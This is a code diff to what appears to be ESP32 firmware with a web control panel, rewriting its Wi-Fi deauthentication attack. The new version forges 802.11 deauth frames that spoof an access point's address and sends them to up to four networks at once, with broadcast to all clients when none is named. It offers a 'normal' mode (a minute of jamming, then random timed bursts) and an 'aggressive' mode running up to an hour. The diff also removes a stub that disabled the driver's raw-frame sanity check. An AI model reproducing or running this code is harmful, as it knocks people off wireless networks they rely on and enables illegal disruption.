@@ -3709,77 +3709,140 @@ static esp_err_t cyber_pcap_get_handler(httpd_req_t *req) {
 }
 
 /* ================= Deauth Injection (deauther repo only) ================= */
+/* ================= Deauth Injection v2 (multi-AP, normal/aggressive) ================= */
+#define DEAUTH_MAX_TARGETS 4
+#define DEAUTH_BURST_MS   8000
+#define DEAUTH_JAM_MIN_MS 60000
+
+typedef struct {
+    bool active;
+    uint8_t bssid[6];
+    uint8_t client[6];
+    int mode;
+    int duration_s;
+} deauth_target_t;
+
+static deauth_target_t s_deauth_targets[DEAUTH_MAX_TARGETS];
 static volatile bool s_deauth_attack_on = false;
 static volatile int s_deauth_attack_count = 0;
 static volatile int s_deauth_last_err = 0;
-static uint8_t s_deauth_target_bssid[6] = {0};
-static uint8_t s_deauth_target_client[6] = {0xff,0xff,0xff,0xff,0xff,0xff};
-
 static uint16_t s_deauth_seq = 0;
+
 static void deauth_frame_build(uint8_t *buf, const uint8_t *bssid, const uint8_t *client) {
     memset(buf, 0, 26);
-    buf[0] = 0xC0; buf[1] = 0x00;           /* deauth */
-    memcpy(buf+4, client, 6);                /* addr1: destination */
-    memcpy(buf+10, bssid, 6);                /* addr2: source (spoofed AP) */
-    memcpy(buf+16, bssid, 6);                /* addr3: BSSID */
+    buf[0] = 0xC0; buf[1] = 0x00;
+    memcpy(buf+4, client, 6);
+    memcpy(buf+10, bssid, 6);
+    memcpy(buf+16, bssid, 6);
     uint16_t seq = (s_deauth_seq & 0x0FFF) << 4;
     buf[22] = seq & 0xFF; buf[23] = (seq >> 8) & 0xFF;
     s_deauth_seq++;
-    buf[24] = 0x07; buf[25] = 0x00;          /* reason: Class 3 frame from nonassociated STA */
+    buf[24] = 0x07; buf[25] = 0x00;
 }
 
-/* Override: allow raw deauth frames (weakened symbol in lib) */
-int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
-    (void)a; (void)b; (void)c;
-    return 0;
-}
-
-static void deauth_attack_task(void *arg) {
+/* Normal: 1 min continuous jam, phir random 30/45/60s gap, phir 8s burst, repeat */
+static void deauth_normal_task(void *arg) {
+    int idx = (int)(intptr_t)arg;
+    if (!s_deauth_targets[idx].active) { vTaskDelete(NULL); return; }
     uint8_t frame[26];
-    /* STA interface upstream channel par tuned hai — wahi use karo */
-    int sent = 0;
-    while (s_deauth_attack_on) {
-        deauth_frame_build(frame, s_deauth_target_bssid, s_deauth_target_client);
-        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
-        if (e == ESP_OK) { sent++; s_deauth_attack_count++; s_deauth_last_err = 0; }
-        else { s_deauth_last_err = (int)e; static int _log=0; if (_log++ < 5) ESP_LOGE("DEAUTH", "tx fail: %s", esp_err_to_name(e)); }
-        vTaskDelay(pdMS_TO_TICKS(50));   /* 20 frames/sec — chalta rahe jab tak Stop na dabayein */
+    int64_t now_ms = esp_timer_get_time() / 1000;
+    int64_t jam_until = now_ms + DEAUTH_JAM_MIN_MS;
+    bool in_jam = true;
+    int64_t burst_until = 0;
+    int64_t next_burst = 0;
+
+    while (s_deauth_attack_on && s_deauth_targets[idx].active) {
+        now_ms = esp_timer_get_time() / 1000;
+        if (in_jam) {
+            if (now_ms >= jam_until) {
+                in_jam = false;
+                int pick = (int)(esp_random() % 3);
+                int gap_s = (pick == 0) ? 30 : (pick == 1) ? 45 : 60;
+                next_burst = now_ms + (int64_t)gap_s * 1000;
+            }
+        } else {
+            if (burst_until == 0 && now_ms >= next_burst) {
+                burst_until = now_ms + DEAUTH_BURST_MS;
+            }
+            if (burst_until > 0 && now_ms >= burst_until) {
+                burst_until = 0;
+                int pick = (int)(esp_random() % 3);
+                int gap_s = (pick == 0) ? 30 : (pick == 1) ? 45 : 60;
+                next_burst = now_ms + (int64_t)gap_s * 1000;
+            }
+        }
+        if (in_jam || burst_until > 0) {
+            deauth_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
+            esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+            if (e == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
+            else { s_deauth_last_err = (int)e; }
+        }
+        vTaskDelay(pdMS_TO_TICKS(50));
     }
-    s_deauth_attack_on = false;
+    s_deauth_targets[idx].active = false;
+    vTaskDelete(NULL);
+}
+
+/* Aggressive: continuous for duration_s seconds */
+static void deauth_aggr_task(void *arg) {
+    int idx = (int)(intptr_t)arg;
+    if (!s_deauth_targets[idx].active) { vTaskDelete(NULL); return; }
+    uint8_t frame[26];
+    int64_t end_ms = (esp_timer_get_time() / 1000) + (int64_t)s_deauth_targets[idx].duration_s * 1000;
+    while (s_deauth_attack_on && s_deauth_targets[idx].active) {
+        int64_t now_ms = esp_timer_get_time() / 1000;
+        if (now_ms >= end_ms) break;
+        deauth_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+        if (e == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
+        else { s_deauth_last_err = (int)e; }
+        vTaskDelay(pdMS_TO_TICKS(50));
+    }
+    s_deauth_targets[idx].active = false;
     vTaskDelete(NULL);
 }
 
 static esp_err_t cyber_deauth_start_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
-    char buf[128]; read_body(req, buf, sizeof(buf));
+    char buf[512]; read_body(req, buf, sizeof(buf));
     cJSON *j = cJSON_Parse(buf);
     if (!j) return send_result(req, false, "bad json");
-    cJSON *bssid = cJSON_GetObjectItem(j, "bssid");
-    cJSON *client = cJSON_GetObjectItem(j, "client");
-    if (!cJSON_IsString(bssid) || strlen(bssid->valuestring) < 17) {
-        cJSON_Delete(j); return send_result(req, false, "bssid required (aa:bb:cc:dd:ee:ff)");
-    }
-    /* parse bssid */
-    unsigned int b[6];
-    if (sscanf(bssid->valuestring, "%x:%x:%x:%x:%x:%x", &b[0],&b[1],&b[2],&b[3],&b[4],&b[5]) != 6) {
-        cJSON_Delete(j); return send_result(req, false, "bad bssid format");
-    }
-    for (int i=0;i<6;i++) s_deauth_target_bssid[i] = (uint8_t)b[i];
-    if (cJSON_IsString(client) && strlen(client->valuestring) >= 17) {
-        if (sscanf(client->valuestring, "%x:%x:%x:%x:%x:%x", &b[0],&b[1],&b[2],&b[3],&b[4],&b[5]) == 6) {
-            for (int i=0;i<6;i++) s_deauth_target_client[i] = (uint8_t)b[i];
-        }
-    } else {
-        memset(s_deauth_target_client, 0xff, 6);   /* broadcast */
-    }
-    cJSON_Delete(j);
-    if (s_deauth_attack_on) return send_result(req, false, "already running");
+    cJSON *targets = cJSON_GetObjectItem(j, "targets");
+    cJSON *mode = cJSON_GetObjectItem(j, "mode");
+    cJSON *dur = cJSON_GetObjectItem(j, "duration");
+    if (!cJSON_IsArray(targets)) { cJSON_Delete(j); return send_result(req, false, "targets array required"); }
+    int m = (cJSON_IsString(mode) && strcmp(mode->valuestring, "aggressive") == 0) ? 1 : 0;
+    int dur_s = cJSON_IsNumber(dur) ? dur->valueint : 5;
+    if (dur_s < 1) dur_s = 1; if (dur_s > 3600) dur_s = 3600;
+    for (int i = 0; i < DEAUTH_MAX_TARGETS; i++) s_deauth_targets[i].active = false;
+    vTaskDelay(pdMS_TO_TICKS(100));
     s_deauth_attack_count = 0;
     s_deauth_attack_on = true;
-    if (xTaskCreate(deauth_attack_task, "deauth", 3072, NULL, 5, NULL) != pdPASS) {
-        s_deauth_attack_on = false;
-        return send_result(req, false, "task create failed");
+    int n = 0;
+    cJSON *t = NULL;
+    cJSON_ArrayForEach(t, targets) {
+        if (n >= DEAUTH_MAX_TARGETS) break;
+        cJSON *b = cJSON_GetObjectItem(t, "bssid");
+        cJSON *c = cJSON_GetObjectItem(t, "client");
+        if (!cJSON_IsString(b) || strlen(b->valuestring) < 17) continue;
+        unsigned int bb[6];
+        if (sscanf(b->valuestring, "%x:%x:%x:%x:%x:%x", &bb[0],&bb[1],&bb[2],&bb[3],&bb[4],&bb[5]) != 6) continue;
+        for (int k=0;k<6;k++) s_deauth_targets[n].bssid[k] = (uint8_t)bb[k];
+        if (cJSON_IsString(c) && strlen(c->valuestring) >= 17) {
+            unsigned int cc[6];
+            if (sscanf(c->valuestring, "%x:%x:%x:%x:%x:%x", &cc[0],&cc[1],&cc[2],&cc[3],&cc[4],&cc[5]) == 6) {
+                for (int k=0;k<6;k++) s_deauth_targets[n].client[k] = (uint8_t)cc[k];
+            } else memset(s_deauth_targets[n].client, 0xff, 6);
+        } else memset(s_deauth_targets[n].client, 0xff, 6);
+        s_deauth_targets[n].mode = m;
+        s_deauth_targets[n].duration_s = dur_s;
+        s_deauth_targets[n].active = true;
+        if (m == 1) xTaskCreate(deauth_aggr_task, "deauth_aggr", 3072, (void*)(intptr_t)n, 5, NULL);
+        else xTaskCreate(deauth_normal_task, "deauth_norm", 3072, (void*)(intptr_t)n, 5, NULL);
+        n++;
     }
+    cJSON_Delete(j);
+    if (n == 0) { s_deauth_attack_on = false; return send_result(req, false, "no valid targets"); }
     return send_result(req, true, NULL);
 }
 
@@ -3789,12 +3852,17 @@ static esp_err_t cyber_deauth_status_handler(httpd_req_t *req) {
     cJSON_AddBoolToObject(r, "running", s_deauth_attack_on);
     cJSON_AddNumberToObject(r, "sent", s_deauth_attack_count);
     cJSON_AddNumberToObject(r, "err", s_deauth_last_err);
+    int active = 0;
+    for (int i = 0; i < DEAUTH_MAX_TARGETS; i++) if (s_deauth_targets[i].active) active++;
+    cJSON_AddNumberToObject(r, "active_targets", active);
+    if (active == 0) s_deauth_attack_on = false;
     return send_json(req, r);
 }
 
 static esp_err_t cyber_deauth_stop_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
     s_deauth_attack_on = false;
+    for (int i = 0; i < DEAUTH_MAX_TARGETS; i++) s_deauth_targets[i].active = false;
     return send_result(req, true, NULL);
 }
 
